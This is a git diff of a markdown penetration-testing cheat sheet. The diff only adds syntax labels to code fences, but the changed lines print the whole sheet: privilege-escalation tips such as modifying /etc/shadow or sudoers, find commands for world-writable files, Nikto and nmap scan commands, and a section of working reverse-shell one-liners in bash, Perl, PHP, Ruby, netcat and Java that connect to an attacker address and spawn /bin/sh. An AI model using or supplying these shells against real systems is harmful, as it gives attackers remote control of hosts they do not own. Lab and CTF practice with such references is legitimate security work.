@@ -15,7 +15,7 @@ pwd » Print Working Directory
 * Look for world writable scripts, directories, chron jobs, SUID files you can modify,
 * Try to modify etc/shadow or etc/sudoers
 * Good sudo commands
-```
+```sh
 sudo -l » All the sudo commands the current user can run 
 sudo su - » Switch user to root
 sudo vi » open any file as root
@@ -24,56 +24,56 @@ sudo nano » open any file as root
 
 __Scripts to find world writable directories/files__
 * World writable directories:
-```
+```sh
 find / \( -wholename '/home/homedir*' -prune \) -o \( -type d -perm -0002 \) -exec ls -ld '{}' ';' 2>/dev/null | grep -v root
 ```
 * World writable directories for root:
-```
+```sh
 find / \( -wholename ‘/home/homedir*’ -prune \) -o \( -type d -perm -0002 \) -exec ls -ld ‘{}’ ‘;’ 2>/dev/null | grep root
 ```
 * Find world writable files in /etc:
-```
+```sh
 find /etc -perm -2 -type f 2>/dev/null
 ```
 * And the following command searches for world writable directories:
-```
+```sh
 find / -writable -type d 2>/dev/null
 ```
 
 __Web Servers__
 * Nikto » Web Server assessment tool to locate vulnerabilities. 
-```
+```sh
 nikto -h [target ip][optional: port] » Default is port 80
 ```
 * Joomla, Wordpress, and other web dev apps often hold credentials in plain text in php files such as configuration.php
 
 __Reverse Shells__
 * bash
-``` 
+```sh 
 bash -i >& /dev/tcp/[attacker IP]/[attacker LPORT] 0>&1 
 ```
 * Perl
-```
+```perl
 perl -e 'use Socket;$i="10.0.0.1";$p=1234;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
 ```
 * PHP
-```
+```php
 php -r '$sock=fsockopen("10.0.0.1",1234);exec("/bin/sh -i <&3 >&3 2>&3");'
 ```
 * Ruby
-```
+```ruby
 ruby -rsocket -e'f=TCPSocket.open("10.0.0.1",1234).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
 ```
 * Netcat
-```
+```sh
 nc -e /bin/sh 10.0.0.1 1234
 ```
 or
-```
+```sh
 rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.0.0.1 1234 >/tmp/f
 ```
 * Java
-```
+```Java
 r = Runtime.getRuntime()
 p = r.exec(["/bin/bash","-c","exec 5<>/dev/tcp/10.0.0.1/2002;cat <&5 | while read line; do \$line 2>&5 >&5; done"] as String[])
 p.waitFor()
@@ -111,7 +111,7 @@ __Meterpreter__
 * type "shell" to drop to native shell
 
 __nmap__  - used for host discovery on local network
-```
+```sh
 nmap  -sn [ip network] » Host discovery ping scan
 nmap -sT [target host] » TCP connect scan
 nmap -sS [target host] » TCP SYN scan
